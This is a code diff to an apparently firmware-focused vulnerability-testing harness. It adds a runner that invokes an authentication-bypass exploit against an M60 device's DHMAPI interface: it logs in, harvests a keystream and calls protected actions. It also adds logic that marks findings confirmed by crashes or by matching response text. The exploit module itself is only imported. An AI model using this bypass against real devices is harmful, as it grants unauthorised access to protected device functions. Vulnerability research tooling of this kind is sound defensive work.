@@ -669,6 +669,61 @@ def run_udp_request(request: dict, timeout: float = 8.0,
             sock.close()
 
 
+def _m60_dhmapi_state(session, timeout: float, log=print) -> dict:
+    state = getattr(session, "_m60_dhmapi_state", None)
+    if state is not None:
+        return state
+    from mango.dynamic import m60_dhmapi
+    client = m60_dhmapi.DHMAPIExploit(
+        f"http://{session.host}:{session.port}", timeout)
+    deadline = time.monotonic() + max(30.0, timeout * 3)
+    uid = client.login_request(deadline)
+    _, keystream = client.harvest_device_settings_and_keystream(
+        uid, deadline)
+    state = {"client": client, "uid": uid, "keystream": keystream,
+             "deadline": deadline}
+    session._m60_dhmapi_state = state
+    return state
+
+
+def run_dhmapi_request(session, request: dict, timeout: float = 8.0,
+                       log=print) -> dict:
+    """Run one reviewed M60 DHMAPI protected action via the auth bypass."""
+    started = time.time()
+    action = str(request.get("dhmapi_action") or "")
+    body = str(request.get("dhmapi_body") or request.get("body") or "")
+    try:
+        state = _m60_dhmapi_state(session, timeout, log=log)
+        prefix, status, _headers, resp = state["client"].call_protected(
+            state["uid"], state["keystream"], action, body,
+            state["deadline"])
+        text = resp.decode("latin-1", "replace")
+        return {
+            "status": "no-crash", "exit": None, "signal": "",
+            "elapsed": round(time.time() - started, 1),
+            "http": status, "resp": text[:300],
+            "resp_full": text[:65536], "resp_len": len(resp),
+            "runtime": "m60_dhmapi", "dhmapi_action": action,
+            "dhmapi_prefix": prefix,
+        }
+    except Exception as exc:                          # noqa: BLE001
+        detail = f"{type(exc).__name__}: {exc}"
+        low = detail.lower()
+        closed = (isinstance(exc, ConnectionError)
+                  or "remote end closed" in low
+                  or "connection reset" in low
+                  or "connection aborted" in low
+                  or "remote disconnected" in low)
+        return {
+            "status": "crash" if closed else "no-listener",
+            "exit": None, "signal": "",
+            "elapsed": round(time.time() - started, 1),
+            "http": "closed-without-response" if closed else "",
+            "detail": detail, "runtime": "m60_dhmapi",
+            "dhmapi_action": action,
+        }
+
+
 def _response_body_text(resp):
     text = str(resp or "")
     head, sep, body = text.partition("\r\n\r\n")
@@ -995,6 +1050,9 @@ def run_queue(report: dict, binary: str, *, rootfs: str | None = None,
                 if not raw_requests:
                     raw_requests = trigger_recipes.raw_lua_requests(
                         recipe, item["queue"])
+                if not raw_requests:
+                    raw_requests = trigger_recipes.raw_dhmapi_requests(
+                        recipe, item["queue"], host=host, port=effective_port)
             if raw_requests:
                 raw_requests[0]["sink_category"] = category
                 requests = [_with_auth(request, request_auth) for request in raw_requests]
@@ -1058,7 +1116,14 @@ def run_queue(report: dict, binary: str, *, rootfs: str | None = None,
                     except OSError:
                         pass
                 log(f"      {function} · {request['param']}={len(request['value'])}B … ")
-                if request.get("protocol") == "lua":
+                if request.get("protocol") == "dhmapi":
+                    if session is None:
+                        result = {"status": "no-listener",
+                                  "detail": "DHMAPI action needs an external session"}
+                    else:
+                        result = run_dhmapi_request(
+                            session, request, timeout=timeout, log=log)
+                elif request.get("protocol") == "lua":
                     from mango.dynamic import lua_runner
                     try:
                         result = lua_runner.run_lua_recipe(
@@ -1083,13 +1148,26 @@ def run_queue(report: dict, binary: str, *, rootfs: str | None = None,
                 if can_exec and item_effect_path and _wait_effect(item_effect_path):
                     result["status"] = "exec-confirmed"
                     result["effect"] = _read_effect(item_effect_path)
+                if recipe and result.get("status") == "no-crash" and not check:
+                    evidence = recipe.get("evidence") or {}
+                    if evidence.get("type") == "response_contains":
+                        needles = evidence.get("contains") or []
+                        if isinstance(needles, str):
+                            needles = [needles]
+                        haystack = str(result.get("resp_full") or
+                                       result.get("resp") or "")
+                        if needles and all(str(n) in haystack for n in needles):
+                            result["status"] = "observation-confirmed"
+                            result["evidence"] = "response_contains"
+                            result["evidence_contains"] = list(needles)
                 log(f"      {result['status']}"
                     + (f" ({result.get('signal')})" if result.get("signal") else ""))
                 row = {"req": request, "result": result}
                 if pre_rows:
                     row["pre_requests"] = pre_rows
                 rows.append(row)
-                if result["status"] in ("crash", "exec-confirmed"):
+                if result["status"] in ("crash", "exec-confirmed",
+                                        "observation-confirmed"):
                     break                            # 有结论了，不用加码
 
             # fwmap-latest 的 retry_on_error：命令注入链全部只得到 no-crash 时，
